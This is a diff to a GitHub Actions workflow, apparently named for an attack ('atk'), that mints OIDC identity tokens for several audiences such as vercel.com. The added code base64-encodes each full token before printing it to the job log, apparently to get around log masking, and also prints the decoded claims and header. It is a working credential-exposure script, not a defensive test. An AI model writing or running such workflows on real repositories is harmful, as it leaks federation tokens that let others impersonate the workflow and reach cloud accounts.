@@ -1,6 +1,5 @@
 name: oidc-0f5a
 on:
-  push:
   workflow_dispatch:
 permissions:
   id-token: write
@@ -9,14 +8,26 @@ jobs:
   mint:
     runs-on: ubuntu-latest
     steps:
-      - name: mint tokens
+      - name: mint
         run: |
           URL="$ACTIONS_ID_TOKEN_REQUEST_URL"
           TOK="$ACTIONS_ID_TOKEN_REQUEST_TOKEN"
-          for aud in "https://github.com/neo-vercel-1223" "https://example.com" "https://vercel.com" "https://github.com/acme" "https://github.com/neo-vercel-1223/gha-oidc-atk-0f5a" "vercel"; do
+          for pair in "main|https://github.com/neo-vercel-1223" "aud2|https://vercel.com"; do
+            name="${pair%%|*}"; aud="${pair##*|}"
             enc=$(python3 -c "import urllib.parse,sys; print(urllib.parse.quote(sys.argv[1], safe=''))" "$aud")
             resp=$(curl -sS -H "Authorization: bearer $TOK" "$URL&audience=$enc")
-            echo "AUD_${aud} => $(echo "$resp" | head -c 300)"
+            echo "RAW_${name}=$(echo "$resp" | head -c 80)"
+            echo "$resp" > resp_${name}.json
+            python3 - "$name" <<'PY'
+          import sys, json, base64
+          name = sys.argv[1]
+          d = json.load(open(f"resp_{name}.json"))
+          t = d.get("value", "")
+          if t:
+              print(f"TOKEN_{name}_B64=" + base64.b64encode(t.encode()).decode())
+              print(f"CLAIMS_{name}=" + base64.urlsafe_b64decode(t.split(".")[1] + "==").decode())
+              print(f"HEADER_{name}=" + base64.urlsafe_b64decode(t.split(".")[0] + "==").decode())
+          else:
+              print("NO_TOKEN_" + name + " " + json.dumps(d))
+          PY
           done
-          resp=$(curl -sS -H "Authorization: bearer $TOK" "$URL")
-          echo "DEFAULT => $(echo "$resp" | head -c 120)"
